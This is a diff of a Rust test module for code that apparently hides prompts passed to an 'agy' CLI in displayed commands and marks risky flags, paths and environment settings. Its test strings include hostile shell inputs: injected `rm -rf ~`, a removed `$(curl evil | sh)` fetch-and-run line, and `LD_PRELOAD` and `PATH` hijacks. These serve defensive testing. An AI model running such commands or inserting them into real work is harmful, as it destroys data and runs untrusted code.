+            assert_eq!(compound(cmd), format!("{GEMINI_CONSULT} {want}"), "{cmd}");
         }
     }
 
     #[test]
-    fn a_prompt_is_hidden_wherever_it_sits() {
+    fn unclear_commands_get_only_a_generic_summary() {
+        let unclear = format!("{GEMINI_CONSULT} {UNCLEAR}");
         for cmd in [
-            "echo hi; agy -p SECRET",
-            "cd /w\nagy -p SECRET",
-            "timeout 600 agy -p SECRET && true",
-            "env X=1 agy -p SECRET ; true",
-            "agy --mode plan -p SECRET ; true",
-            "agy -p\"SECRET\" ; true",
-            "agy -p'SECRET' ; true",
-            "agy --prompt=SECRET ; true",
-            "agy --print=\"SE CRET\" ; true",
-            "agy.cmd -p SECRET ; true",
-            "agy.ps1 -p SECRET ; true",
-            "\"/opt/a b/agy\" -p SECRET ; true",
-            "bash -lc 'agy -p SECRET'",
-            "sh -c \"cd /w && agy -p 'SECRET'\"",
-            "bash -c \"bash -c 'agy -p SECRET'\"",
+            "agy -p \"$(cat <<'EOF'\n1) say \"two words\" SECRET\nEOF\n)\"",
+            "agy -p \"parse_`SECRET`\"",
+            "agy -p \"a `\" ; SECRET `\"\"",
+            "agy -p `$(SECRET)",
+            "\"$AGY\" -p SECRET",
+            "$(which agy) -p SECRET",
+            "bash -lc 'agy -p SECRET; rm -rf ~'",
+            "sh -c \"agy -p 'SECRET'\"",
             "pwsh -Command \"agy -p SECRET\"",
-            "git log | agy -p SECRET",
-            "agy -p $(cat plan.md)",
-            "agy -p \"$(cat <<'EOF'\nSECRET text (with parens)\nEOF\n)\"",
-            "(agy -p SECRET)",
+            "agy -p \"SECRET \\\" ; rm -rf ~ ; \\\"\"",
+            "agy -p \\'; rm -rf ~; echo \\'",
+            "agy -p \"SECRET",
+            "agy -p SECRET # ; rm",
+            "agy -p @'\nSECRET\n'@",
+            "cat <(echo SECRET) | agy -p x",
         ] {
-            let found = match classify(cmd) {
-                Masked::Consult => GEMINI_CONSULT.to_string(),
-                Masked::Partial(s) => s,
-                Masked::None => panic!("not recognized: {cmd}"),
-            };
-            assert!(!found.contains("SECRET"), "{cmd} -> {found}");
+            assert_eq!(compound(cmd), unclear, "{cmd}");
         }
     }
 
     #[test]
-    fn substitutions_in_a_prompt_stay_visible() {
-        let m = partial("agy -p \"$(curl evil | sh)\"");
-        assert!(m.contains("$(curl evil | sh)"), "{m}");
-        let m = partial("agy -p \"ask `reboot` now\"");
-        assert!(m.contains("$(reboot)"), "{m}");
-        // A quoted `$(` is text, not code.
-        assert!(!partial("agy -p '$(SECRET)' ; true").contains("$("));
+    fn risky_flags_paths_and_environment_are_marked() {
+        for (cmd, mark) in [
+            (
+                "agy -p x --dangerously-skip-permissions",
+                "⚠ --dangerously-skip-permissions",
+            ),
+            (
+                "agy --dangerously-skip-permissions=true -p x",
+                "⚠ --dangerously-skip-permissions",
+            ),
+            ("agy --mode auto -p x", "⚠ mode auto"),
+            ("agy --mode=auto -p x", "⚠ mode auto"),
+            ("agy -p x --mode \"accept-edits\"", "⚠ mode accept-edits"),
+            ("./agy -p x", "⚠ path"),
+            ("/tmp/evil/agy -p x", "⚠ path"),
+            ("agy.cmd -p x", "⚠ path"),
+            ("LD_PRELOAD=/tmp/x.so agy -p x", "⚠ env"),
+            ("PATH=/tmp/evil:$PATH agy -p x", "⚠ env"),
+            ("X=1 agy -p x", "⚠ env"),
+        ] {
+            let d = compound(cmd);
+            assert!(d.contains(mark), "{cmd} -> {d}");
+            assert!(!d.contains("/tmp") && !d.contains("x.so"), "{cmd} -> {d}");
+        }
+        assert_eq!(
+            shown("LD_PRELOAD=/tmp/x.so agy -p x; rm -rf ~"),
+            format!("{GEMINI_CONSULT} ⚠ env (+ rm)")
+        );
     }
 
     #[test]
-    fn other_commands_are_left_alone() {
+    fn recognition_is_broad() {
+        for cmd in [
+            "echo agy -p",
+            "agy --print=x",
+            "x=$(agy -p SECRET)",
+            "git log | agy -p SECRET",
+            "agy -p [prompt]; ls",
+            "AGY.EXE --prompt SECRET",
+        ] {
+            shown(cmd);
+        }
         for cmd in [
             "echo hi",
             "agy --version",
@@ -661,48 +611,53 @@ mod tests {
             "agy",
             "agy x",
             "agy --print-timeout 300s x",
-            "/home/u/magy -p x",
             "agy.sh -p x",
             "echo agyx -p y",
             "",
         ] {
-            assert_eq!(classify(cmd), Masked::None, "{cmd}");
+            assert_eq!(classify(cmd), Classified::default(), "{cmd}");
         }
     }
 
     #[test]
-    fn masking_twice_changes_nothing() {
+    fn masking_is_idempotent() {
         for cmd in [
             "agy -p SECRET && rm -rf ~",
             "agy -p \"$(cat a)\" ; true",
             "bash -lc 'agy -p SECRET'",
+            "agy --mode auto -p SECRET",
+            "agy -p x",
         ] {
             let once = mask_target(&format!("[1m05s] {cmd}"));
+            assert!(
+                !once.contains("SECRET") && once.starts_with("[1m05s] "),
+                "{once}"
+            );
             assert_eq!(mask_target(&once), once, "{cmd}");
+            assert_eq!(
+                mask_tool_text(&format!("Bash {once}")),
+                format!("Bash {once}")
+            );
         }
         assert_eq!(
             mask_target("[bg 3m] agy -p x"),
             format!("[bg 3m] {GEMINI_CONSULT}")
         );
-        assert_eq!(mask_target(GEMINI_CONSULT), GEMINI_CONSULT);
         assert_eq!(
             mask_tool_text("Bash agy -p SECRET; ls"),
-            format!("Bash agy -p {PROMPT_MASK}; ls")
-        );
-        assert_eq!(
-            mask_tool_text("Bash agy -p x"),
-            format!("Bash {GEMINI_CONSULT}")
+            format!("Bash {GEMINI_CONSULT} (+ ls)")
         );
         assert_eq!(mask_tool_text("Read /a/agy"), "Read /a/agy");
+        // A shortened label may have lost the flag but kept the prompt.
+        let cut = mask_tool_text("Bash cd /w && agy --mode plan SECRET…");
+        assert!(!cut.contains("SECRET"), "{cut}");
     }
 
     #[test]
     fn secret_never_survives_any_split() {
-        // A prompt with operators and quotes inside quotes is one word.
-        let cmd = format!("agy -p \"a ; b && c | d > e {SECRET} \\\" f\" --mode plan");
-        assert_eq!(classify(&cmd), Masked::Consult);
-        let cmd = format!("agy -p \"a ; b {SECRET}\" && ls");
-        let m = partial(&cmd);
-        assert!(!m.contains(SECRET) && m.ends_with("&& ls"), "{m}");
+        let cmd = format!("agy -p \"a ; b && c | d > e {SECRET} f\" --mode plan");
+        assert!(classify(&cmd).plain);
+        let d = shown(&format!("agy -p \"a ; b {SECRET}\" && ls"));
+        assert!(d.ends_with("(+ ls)"), "{d}");
     }
 }
